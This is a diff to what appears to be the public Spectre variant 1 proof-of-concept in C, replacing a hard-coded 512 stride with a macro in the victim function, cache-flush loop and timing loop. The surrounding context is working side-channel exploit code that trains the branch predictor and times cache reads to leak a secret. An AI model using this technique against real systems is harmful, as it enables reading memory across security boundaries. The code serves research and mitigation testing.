@@ -34,7 +34,8 @@ uint8_t array1[160] = {
   16
 };
 uint8_t unused2[64];
-uint8_t array2[256 * 512];
+#define ARRAY2_CHAR_SIZE 512
+uint8_t array2[256 * ARRAY2_CHAR_SIZE];
 
 char * secret = "The Magic Words are Squeamish Ossifrage.";
 
@@ -44,7 +45,7 @@ uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
 #pragma GCC optimize ("O2")
 void victim_function(size_t x) {
   if (x < array1_size) {
-    temp &= array2[array1[x] * 512];
+    temp &= array2[array1[x] * ARRAY2_CHAR_SIZE];
   }
 }
 #pragma GCC pop_options
@@ -109,7 +110,7 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
 
     /* Flush array2[256*(0..255)] from cache */
     for (i = 0; i < 256; i++)
-      flush( & array2[i * 512]); /* intrinsic for clflush instruction */
+      flush( & array2[i * ARRAY2_CHAR_SIZE]); /* intrinsic for clflush instruction */
 
     /* 30 loops: 5 training runs (x=training_x) per attack run (x=malicious_x) */
     training_x = tries % array1_size;
@@ -131,7 +132,7 @@ void readMemoryByte(size_t malicious_x, uint8_t value[2], int score[2]) {
     /* Time reads. Order is lightly mixed up to prevent stride prediction */
     for (i = 0; i < 256; i++) {
       mix_i = ((i * 167) + 13) & 255;
-      addr = & array2[mix_i * 512];
+      addr = & array2[mix_i * ARRAY2_CHAR_SIZE];
       time = timed_read(addr);
       if (time <= CACHE_HIT_THRESHOLD && mix_i != array1[tries % array1_size])
         results[mix_i]++; /* cache hit - add +1 to score for this value */
